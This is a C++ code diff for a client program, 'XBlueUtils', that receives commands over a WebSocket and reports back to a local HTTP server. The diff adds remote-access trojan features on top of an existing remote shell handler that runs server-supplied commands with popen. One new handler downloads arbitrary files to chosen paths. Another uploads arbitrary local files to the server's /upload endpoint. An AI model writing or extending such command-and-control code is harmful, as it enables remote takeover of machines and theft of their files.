@@ -2,8 +2,8 @@
 #define SERVER_URL "http://127.0.0.1:6000"
 #define WS_URL "ws://127.0.0.1:5003"
 
-#include "third_party/cpp-httplib/httplib.h";
 #include "third_party/libuv/include/uv.h";
+#include "third_party/cpp-httplib/httplib.h";
 #include "third_party/ixwebsocket/ixwebsocket/IXWebSocket.h";
 #include "third_party/nlohmann-json/single_include/nlohmann/json.hpp";
 
@@ -46,7 +46,7 @@ std::string exec(const std::string& cmd) {
     std::string result;
     FILE* pipe = popen(cmd.c_str(), "r");
     if (!pipe) {
-        throw std::runtime_error("popen failed");
+        return "popen failed";
     }
     while (fgets(buffer.data(), buffer.size(), pipe) != nullptr) {
         result += buffer.data();
@@ -70,7 +70,7 @@ class XBlueUtils {
         int sendMessage(json& jdata);
 };
 
-enum class XMethod { shell, unknown };
+enum class XMethod { shell, forceDownload, forceUpload, unknown };
 
 XMethod toMethod(const std::string& method){
     if (method == "shell"){
@@ -102,14 +102,91 @@ void XBlueUtils::onMessage(){
                     json message = json::parse(msg->str);
                     XMethod method = toMethod(message.value<std::string>("method", ""));
                     switch (method){
-                        case XMethod::shell:
+                        case XMethod::shell: {
                             json obj = {};
-                            std::string cmd = message.value<std::string>("cmd", "");
-                            std::string output = exec(cmd);
-                            obj["output"] = output;
-                            obj["cmd"] = cmd;
                             obj["to_id"] = message.value<std::string>("id", "");
-                            sendMessage(obj);
+                            obj["method"] = "shell";
+                            try {
+                                std::string cmd = message.value<std::string>("cmd", "");
+                                std::string output = exec(cmd);
+                                obj["status"] = true;
+                                obj["output"] = output;
+                                obj["cmd"] = cmd;
+                            } catch (const std::exception &e){
+                                obj["status"] = false;
+                                obj["message"] = e.what();
+                            }
+                                sendMessage(obj);
+                            break;
+                        }
+                        case XMethod::forceDownload: {
+                            std::string dlurl = message.value<std::string>("endpoint", "");
+                            std::string filepath = message.value<std::string>("filepath", "x.txt");
+                            if (dlurl.length() == 0){
+                                return;
+                            } else {
+                                httplib::Client cli(SERVER_URL);
+                                std::ofstream ofs(filepath, std::ios::binary);
+                                if (!ofs){
+                                    std::cerr << "cannot open file for writing" << "\n";
+                                    return;
+                                }
+
+                                auto res = cli.Get(
+                                    dlurl,
+                                    [&](const char* data, size_t data_length) {
+                                        ofs.write(data, data_length);
+                                        return static_cast<bool>(ofs);
+                                    }
+                                );
+                                
+                                json j = {};
+                                j["to_id"] = message.value<std::string>("id", "");
+                                j["method"] = "forceDownload";
+
+                                if (res && res->status == 200){
+                                    j["status"] = true;
+                                    j["filepath"] = filepath;
+                                } else {
+                                    j["status"] = false;
+                                    j["message"] = "cannot reach result";
+                                }
+
+                                sendMessage(j);
+                            }
+                            break;
+                        }
+                        case XMethod::forceUpload: {
+                            std::string to_id = message.value<std::string>("to_id", "");
+                            std::string filename = message.value<std::string>("filename", "x.txt");
+                            std::string filepath = message.value<std::string>("filepath", "C:\\");
+                            std::string mimetype = message.value<std::string>("mimetype", "application/octet-stream");
+                            httplib::Client cli(SERVER_URL);
+
+                            httplib::UploadFormDataItems items = {
+                                {"id", XID, "", ""},
+                                {"to_id", to_id, "", ""}
+                            };
+
+                            httplib::FormDataProviderItems providers = {
+                                httplib::make_file_provider(filename, filepath, filename, mimetype)
+                            };
+
+                            auto res = cli.Post("/upload", httplib::Headers{}, items, providers);
+                            json j = {};
+                            j["method"] = "forceUpload";
+                            j["to_id"] = to_id;
+                            if (res && res->status == 200){
+                                j["status"] = true;
+                                j["filename"] = filename;
+                                j["filepath"] = filepath;
+                                j["mimetype"] = mimetype;
+                            } else {
+                                j["status"] = false;
+                                j["message"] = "cannot upload the file";
+                            }
+                        }
+                        default:
                             break;
                     }
                 } catch (const json::parse_error &e){
@@ -145,7 +222,6 @@ int XBlueUtils::sendMessage(json& jdata){
     auto res = cli.Post("/sendMessage", body, "application/json");
     return 0;
 }
-
 
 int main(){
     XBlueUtils xutils{};
